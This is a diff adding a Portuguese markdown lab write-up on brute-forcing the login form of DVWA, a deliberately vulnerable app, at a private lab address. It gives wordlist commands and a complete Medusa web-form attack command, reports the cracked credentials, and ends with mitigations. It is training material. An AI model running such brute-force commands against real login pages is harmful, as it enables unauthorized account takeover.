@@ -1,0 +1,99 @@
+# 🌐 Cenário: Ataque de força bruta em formulário web (DVWA)
+
+# 1. Acesso à aplicação web
+URL acessada no navegador:
+http://192.168.56.101/dvwa/login.php
+
+---
+
+# 2. Tentativa manual de login
+
+Usuário:
+admin
+
+Senha:
+123456
+
+Resultado:
+Login failed (falha na autenticação)
+
+---
+
+# 3. Análise da requisição com DevTools (F12)
+
+Passos:
+- Pressionar F12 no navegador
+- Acessar aba "Network"
+- Clicar em "Login"
+- Selecionar a requisição "login.php"
+- Acessar aba "Payload"
+
+Parâmetros identificados:
+
+username=admin  
+password=123456  
+Login=Login  
+
+Mensagem de erro identificada:
+Login failed
+
+---
+
+# 4. Criação de wordlists (Kali Linux)
+
+Usuários:
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+
+Senhas:
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+---
+
+# 5. Ataque de força bruta com Medusa
+
+Comando:
+medusa -h 192.168.56.101 \
+-U users.txt \
+-P pass.txt \
+-M web-form \
+-m "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" \
+-t 6
+
+Explicação:
+-h → alvo
+-U → lista de usuários
+-P → lista de senhas
+-M web-form → módulo para formulários web
+-m → define:
+   URL do login
+   parâmetros do formulário
+   mensagem de erro (usada como referência de falha)
+-t 6 → número de threads
+
+---
+
+# 6. Resultado do ataque
+
+Credenciais válidas encontradas:
+Usuário: admin
+Senha: password
+
+Acesso ao painel DVWA obtido com sucesso.
+
+---
+
+# Observações
+
+- O sistema permite múltiplas tentativas de login sem bloqueio
+- Não há proteção contra automação (bots)
+- Mensagem de erro é previsível e facilita o ataque
+
+
+# 🛡️ Mitigações
+
+- Implementar CAPTCHA para evitar automação
+- Limitar tentativas de login (rate limit)
+- Bloquear IP após várias falhas
+- Utilizar autenticação multifator (MFA)
+- Evitar mensagens de erro explícitas ("Login failed")
+- Implementar WAF (Web Application Firewall)
